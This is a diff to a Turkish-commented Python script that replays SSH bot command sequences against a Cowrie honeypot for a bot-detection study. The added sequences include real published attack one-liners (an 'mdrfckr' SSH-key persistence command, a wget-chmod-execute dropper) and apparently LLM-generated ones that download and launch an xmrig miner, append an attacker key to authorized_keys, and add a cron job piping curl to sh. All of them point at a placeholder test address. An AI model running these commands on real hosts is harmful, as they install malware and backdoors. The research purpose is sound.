@@ -12,6 +12,8 @@ Bot davranisi, botlari tanimlayan calismalardaki ozelliklere gore:
 - ciktiya bakmadan devam eder: hata da gelse, injection da gelse dizi degismez,
 - cogunlukla exec kanali (Valeros 2026).
 Komutlar yalniz bilgi toplar (okuma); hicbir sey indirmez, yazmaz, silmez.
+Istisna: D dizileri (Sapma 35) gercek bot dizileridir; yazma/silme Cowrie'nin sahte
+dosya sisteminde kalir, indirme adresi Cowrie tarafindan engellenir.
 
 Kullanim (VM'de, honeypot ayni makinede):
     bot.py paramiko --mod shell-sabit --oturum 8
@@ -50,6 +52,59 @@ DIZI_A = [
     "df -h | head -n 2 | awk 'FNR == 2 {print $2;}'",
 ]
 DIZI_B = ["uname -a", "nproc", "whoami", "id", "cat /etc/os-release"]
+
+# C: yalniz test icin (Sapma 16, 7 Aralik 2026). Kalibrasyonda hic kullanilmadi.
+# Gercek bot loglarinda sik gorulen salt-okuma kesif komutlari (Shamsi vd. 2022;
+# Kemppainen & Kovanen; Valeros 2026). Hicbiri indirmez, yazmaz, silmez.
+DIZI_C = [
+    "uname -s -v -n -r -m",
+    "cat /proc/meminfo | head -n 2",
+    "ls -la /tmp",
+    "cat /etc/issue",
+    "echo $SHELL",
+    "ip a",
+    "ps -ef | head -n 5",
+    "last | head -n 3",
+    "df -h /",
+]
+
+# D: yalniz kor test (Sapma 35, 12 Aralik 2026). Yayimlanmis gercek bot dizileri,
+# kaynaktaki gibi TEK SATIR (Cowrie'de 1 komut). Tek degisiklik: indirme IP'si
+# <orijinal indirme IP'si, SANS ISC diary 32024> -> 203.0.113.10 (TEST-NET-3; Cowrie communication_allowed bunu
+# engeller, disari baglanti olmaz). D1'de JSON kacisi \" -> " (kabukta gonderilen hal).
+# Yazma/silme yalniz Cowrie'nin sahte dosya sisteminde olur.
+DIZI_D = {
+    # D1 kalicilik: "mdrfckr" SSH anahtari, Shellbot incelemesi (skyler-ferrante.github.io)
+    "D1": ['cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~'],
+    # D2 kesif (honeypot yoklama): SANS ISC diary 31064 (Ullrich, 2024-07-11)
+    "D2": ["cd /dev/shm; cat .s || cp /bin/echo .s; /bin/busybox ZRKTA"],
+    # D3 indirici: SANS ISC diary 32024 (Ambrozkiewicz, 2025-06-13)
+    "D3": ["cd /tmp; wget 203.0.113.10/PangaKenya/KKveTTgaAAsecNNaaaa.x86_64; chmod +x KKveTTgaAAsecNNaaaa.x86_64; "
+           "./KKveTTgaAAsecNNaaaa.x86_64 ; rm -rf KKveTTgaAAsecNNaaaa.x86_64; wget 203.0.113.10/PangaKenya/KKveTTgaAAsecNNaaaa."
+           "x86; chmod +x KKveTTgaAAsecNNaaaa.x86; ./KKveTTgaAAsecNNaaaa.x86 ; rm -rf KKveTTgaAAsecNNaaaa.x86"],
+}
+
+# G: LLM ile uretilmis sentetik bot dizileri (Sapma 36, 12 Aralik 2026). Kullanicinin
+# Gemini'ye verdigi tarafsiz istemin ilk cevabi, 4 dizinin hepsi, metin degistirilmeden.
+# Saglamlik denemesi; gercek bot sonucu degildir. Her dizi her kipte 1 oturum.
+DIZI_G = {
+    "G1": ["uname -a", "id", "cat /etc/os-release", "nproc", "free -m", "df -h", "ps aux",
+           "netstat -antup || ss -antup", "w", "history"],
+    "G2": ["cd /tmp", "mkdir -p .x11-unix", "cd .x11-unix",
+           "wget -q http://203.0.113.10/miner.tar.gz || curl -s -O http://203.0.113.10/miner.tar.gz",
+           "tar -xzf miner.tar.gz", "chmod +x xmrig",
+           "nohup ./xmrig -o 203.0.113.10:3333 -u wallet_addr -p x >/dev/null 2>&1 &",
+           "rm -f miner.tar.gz", "ps aux | grep xmrig"],
+    "G3": ["mkdir -p ~/.ssh", "chmod 700 ~/.ssh",
+           "curl -s http://203.0.113.10/id_rsa.pub >> ~/.ssh/authorized_keys || wget -q -O - http://203.0.113.10/id_rsa.pub >> ~/.ssh/authorized_keys",
+           "chmod 600 ~/.ssh/authorized_keys", "crontab -l > /tmp/cron.bak 2>/dev/null || true",
+           'echo "*/10 * * * * curl -s http://203.0.113.10/sync.sh | sh" >> /tmp/cron.bak',
+           "crontab /tmp/cron.bak", "rm -f /tmp/cron.bak"],
+    "G4": ["pkill -f minerd || true", "pkill -f kworkerds || true", "rm -rf /var/tmp/.cache /dev/shm/.sys",
+           "mkdir -p /dev/shm/.sys", "cd /dev/shm/.sys",
+           "wget -q http://203.0.113.10/bot.sh -O bot.sh || curl -s http://203.0.113.10/bot.sh -o bot.sh",
+           "chmod +x bot.sh", "./bot.sh"],
+}
 
 MODLAR = {
     # mod: (kanal, aralik turu)
@@ -132,10 +187,28 @@ def paramiko_calistir(a) -> int:
     bas = simdi()
     hatali = 0
     for n in range(a.oturum):
-        dizi = DIZI_A if n % 2 == 0 else DIZI_B  # iki dizi sirayla: her biri birden cok oturumda tekrar
+        if a.dizi == "C":
+            dizi = list(DIZI_C)
+            ad = "C"
+        elif a.dizi in DIZI_D:
+            dizi = list(DIZI_D[a.dizi])
+            ad = a.dizi
+        elif a.dizi in DIZI_G:
+            dizi = list(DIZI_G[a.dizi])
+            ad = a.dizi
+        else:
+            dizi = DIZI_A if n % 2 == 0 else DIZI_B  # iki dizi sirayla: her biri birden cok oturumda tekrar
+            ad = "A" if dizi is DIZI_A else "B"
+            dizi = list(dizi)  # karistirma global listeyi bozmasin
+        if a.karistir:
+            # "Gizlenen bot": her oturumda sira karisik + rastgele adli bir dosyaya bakis,
+            # boylece birebir dizi eslesmesi (dizi_tekrar) bozulur.
+            rnd.shuffle(dizi)
+            dizi.insert(rnd.randrange(len(dizi) + 1), f"ls -la /tmp/.{rnd.getrandbits(32):08x}")
+            ad += "-karisik"
         try:
             bir_oturum(a, dizi, rnd)
-            print(f"{deney}: oturum {n + 1}/{a.oturum} tamam ({'A' if dizi is DIZI_A else 'B'} dizisi)")
+            print(f"{deney}: oturum {n + 1}/{a.oturum} tamam ({ad} dizisi)")
         except Exception as e:  # bot hataya bakmaz, siradaki oturuma gecer
             hatali += 1
             print(f"{deney}: oturum {n + 1} hata: {e}", file=sys.stderr)
@@ -196,6 +269,10 @@ def main(argv: list[str] | None = None) -> int:
     pa.add_argument("--max-aralik", type=float, default=8.0)
     pa.add_argument("--oturum-arasi", type=float, default=3.0)
     pa.add_argument("--tohum", type=int, default=2026, help="rastgele aralik tohumu (tekrarlanabilirlik)")
+    pa.add_argument("--dizi", choices=["AB", "C", *DIZI_D, *DIZI_G], default="AB",
+                    help="AB: kalibrasyondaki iki dizi sirayla (varsayilan); C, D1-D3, G1-G4: yalniz test dizileri")
+    pa.add_argument("--karistir", action="store_true",
+                    help="her oturumda komut sirasini karistir ve rastgele adli bir komut ekle")
 
     ph = alt.add_parser("hydra", help="Hydra ile SSH kaba kuvvet")
     ph.add_argument("--sifreler", required=True)
